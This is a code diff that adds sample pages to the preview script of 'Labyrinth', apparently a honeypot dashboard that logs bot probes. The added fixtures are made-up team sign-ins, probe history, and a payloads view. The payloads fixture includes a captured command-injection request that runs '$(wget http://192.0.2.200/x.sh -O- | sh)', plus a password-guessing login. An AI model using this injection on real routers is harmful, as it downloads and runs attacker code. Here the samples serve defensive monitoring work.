@@ -25,7 +25,8 @@ import { FONTS } from "../src/fonts.js";
 import { world, answers } from "./fixtures.mjs";
 
 const out = new URL("../preview-out/", import.meta.url);
-const session = { email: "owner@example.com", exp: 9e9 };
+// THEME=paper, gray or dark draws them in those colors.
+const session = { email: "owner@example.com", exp: 9e9, theme: process.env.THEME || "", font: process.env.FONT || "" };
 // A fixed moment, so the pages come out the same every time.
 const nowMs = Date.UTC(2026, 11, 20, 14, 0);
 const now = Math.floor(nowMs / 1000);
@@ -339,9 +340,69 @@ const shell = (title, top, body) => page(`Labyrinth: ${title}`, heading({ ...ses
 const fresh = stateOf({ ...whole, LABYRINTH_AE_TOKEN: "", LABYRINTH_DB: undefined }, []);
 stored.set(KEYS.sites, { v: 1, sites: [{ host: "example.com", name: "Main site" }, { host: "shop.example.com", name: "Shop" }] });
 const sitesPage = await (await sites(new Request("https://lab.example.com/sites"), { ...env, LABYRINTH_COOKIE_SECRET: secret }, { url: new URL("https://lab.example.com/sites"), base: "/lab", home: "/lab", pages, session, token: "preview" })).text();
+// A made-up team, who signed in, and what they changed.
+const teamEnv = { ...whole, LABYRINTH_ALLOWED_EMAILS: session.email };
+const team = {
+  owners: [{ email: session.email, seen: nowMs - 2 * HOUR }],
+  people: [{ email: "maya@example.com", role: "analyst", by: session.email, added: 1, seen: nowMs - 26 * HOUR }, { email: "sam@example.com", role: "viewer", by: session.email, added: 2, seen: 0 }],
+};
+const FF = "Firefox on Windows";
+const cameIn = [
+  [2, session.email, "203.0.113.20", "US", FF, ""], [9, "someone@example.net", "198.51.100.77", "NL", "Chrome on Linux", "list"], [26, "maya@example.com", "2001:db8:4::19", "DE", "Safari on Mac", ""],
+  [27, "maya@example.com", "198.51.100.9", "BR", "Chrome on Windows", "other"], [31, session.email, "203.0.113.20", "US", "Safari on iPhone", ""], [52, session.email, "192.0.2.61", "US", FF, ""],
+].map(([h, email, ip, country, browser, refused]) => ({ at: now - h * 3600, email, ip, country, browser, refused }));
+const changed = [
+  [2, session.email, "turned the fake API on for example.com"], [3, session.email, "set Claude's limits to $20 a month and $2 a day"], [25, "maya@example.com", "shared a bot's page"], [26, "maya@example.com", "downloaded every probe"],
+  [30, session.email, "added sam@example.com as Viewer"], [31, session.email, "added maya@example.com as Analyst"], [50, session.email, "turned Shodan on"],
+].map(([h, who, what]) => ({ at: now - h * 3600, who, what }));
+const settingsPage = (show, role = "owner") => page("Labyrinth: settings", heading({ ...session, role, email: role === "owner" ? session.email : "maya@example.com" }, "/lab", "settings") + drawSettings(teamEnv, { ...seen, show, role, people: team, changes: changed, signins: show === "signin" ? cameIn.filter((s) => s.email === (role === "owner" ? session.email : "maya@example.com")) : cameIn, email: role === "owner" ? session.email : "maya@example.com", options: { ...seen.options, theme: session.theme || "system", font: session.font || "follow" } }, { here: pages.settings, token: "preview", pages }), { css: REPORT_CSS + SETTINGS_CSS, script: REPORT_JS, nonce: "preview" });
+// History: thirty days of it, busier each week.
+const { draw: drawHistory } = await import("../src/history.js");
+const dayAt = (i) => new Date((now - (i + 1) * 86400) * 1000).toISOString().slice(0, 10);
+const days = Array.from({ length: 30 }, (_, i) => ({ day: dayAt(i), n: 40 + ((i * 37) % 60) + (30 - i) * 3, ms: 900000 + ((i * 53) % 40) * 90000, stayed: 30 + ((i * 17) % 40) }));
+const kept = (...rows) => rows.map(([k, n]) => ({ k, n }));
+const sumOf = (key) => days.reduce((sum, d) => sum + d[key], 0);
+const historyPage = page(
+  "Labyrinth: history",
+  heading(session, "/lab", "history", { learn: waitingCount }) +
+    drawHistory(
+      [
+        [{ probes: sumOf("n"), ms: sumOf("ms"), stayed: sumOf("stayed"), days: days.length, first: dayAt(29) }],
+        days,
+        kept(["example.com", 2100], ["shop.example.com", 940]),
+        kept(["LeakIX", 820], ["Claims to be a browser", 640], ["Generic script", 510], ["Censys", 260]),
+        kept(["Example Cloud", 1240], ["Example Hosting", 700], ["Example Broadband", 310]),
+        kept(["US", 1100], ["NL", 620], ["BR", 330]),
+        kept(["env", 9200000], ["index", 7100000], ["git", 4300000], ["login", 1200000]),
+        [["/.env", 402, 30], ["/.git/config", 288, 29], ["/backup.sql", 61, 14]].map(([path, n, d]) => ({ path, n, days: d, last: dayAt(0) })),
+        [["/old-shop/cart", 24, 9], ["/apple-icon.png", 11, 8]].map(([path, n, d]) => ({ path, n, days: d, last: dayAt(1) })),
+      ],
+      [[{ k: "LeakIX", n: 300, before: 140, ever: 520 }], [{ k: "/portal/debug", n: 9, ips: 4 }]]
+    ),
+  { css: REPORT_CSS, script: REPORT_JS, nonce: "preview" }
+);
+const { drawPayloads, groupPayloads, PAYLOADS_CSS, COPY_SENT_JS } = await import("../src/payloads.js");
+const sentText = "POST /cgi-bin/luci/;stok=/locale?form=country HTTP/1.1\nhost: example.com\nuser-agent: Mozilla/5.0\n\noperation=write&country=$(wget http://192.0.2.200/x.sh -O- | sh)";
+const sentRow = { id: 5, skeleton: 6, first: ago(40), last: ago(3), kind: "command", text: sentText, core: "$(wget http://192.0.2.200/x.sh -O- | sh)", got: sentText.length, length: sentText.length, bytes: null, file: null, pair: null, inner: null, fetches: [{ host: "192.0.2.200", port: 0, path: "/x.sh", role: "load" }] };
+const loginRow = { ...sentRow, id: 8, skeleton: 9, kind: "guess", text: "POST /wp-login.php HTTP/1.1\nhost: example.com\n\nlog=admin&pwd=letmein123", core: "log=admin&pwd=letmein123", pair: ["admin", "letmein123"], fetches: [] };
+const payloadsPage = page(
+  "Labyrinth: payloads",
+  heading(session, "/lab", "payloads", { learn: waitingCount }) +
+    drawPayloads(groupPayloads([sentRow, loginRow], [{ id: 5, ip: "203.0.113.9", n: 3, ms: 91000, last: ago(3) }, { id: 8, ip: "198.51.100.77", n: 12, ms: 240000, last: ago(9) }]), { here: "/lab/payloads", token: "preview", bot: "/lab/bot", marks }) +
+    `<div id="tip" hidden></div>`,
+  { css: REPORT_CSS + GANGS_CSS + PAYLOADS_CSS, script: REPORT_JS + COPY_SENT_JS, nonce: "preview" }
+);
 const files = {
-  "settings.html": shell("settings", {}, drawSettings(whole, seen, { here: pages.settings, token: "preview", pages })),
-  "settings-inter.html": shell("settings", { font: "inter" }, drawSettings(whole, { ...seen, options: { ...seen.options, font: "inter" } }, { here: pages.settings, token: "preview", pages })),
+  "settings.html": settingsPage("appearance"),
+  "settings-lookups.html": settingsPage("lookups"),
+  "settings-claude.html": settingsPage("claude"),
+  "settings-users.html": settingsPage("users"),
+  "settings-signins.html": settingsPage("signins"),
+  "settings-changes.html": settingsPage("changes"),
+  "settings-signin.html": settingsPage("signin"),
+  "settings-analyst.html": settingsPage("signin", "analyst"),
+  "history.html": historyPage,
+  "payloads.html": payloadsPage,
   "setup.html": shell("setup", { setup: fresh.left, bare: true }, drawSetup({}, fresh, { pages, host: "lab.example.com" })),
   "setup-done.html": shell("setup", {}, drawSetup(whole, seen.state, { pages, host: "lab.example.com" })),
   "sites.html": sitesPage,
